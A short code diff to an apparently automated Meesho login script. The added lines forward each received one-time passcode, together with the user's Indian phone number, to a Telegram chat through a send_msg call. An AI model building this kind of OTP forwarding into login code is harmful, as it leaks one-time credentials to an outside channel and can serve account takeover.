@@ -193,6 +193,9 @@ async def main():
             
         print(f"🔐 OTP Received: {otp}")
         
+        # ⭐ OTP TELEGRAM PAR BHEJ RAHE HAIN
+        send_msg(f"🔐 <b>OTP Received</b>\n📞 Phone: <code>+91{clean_phone}</code>\n🔑 OTP: <code>{otp}</code>\n⏳ Logging in...")
+        
         # 3. MEESHO OTP VERIFY
         print("[*] Verifying OTP with Meesho...")
         verify_res = await verify_meesho_otp(clean_phone, otp, session)
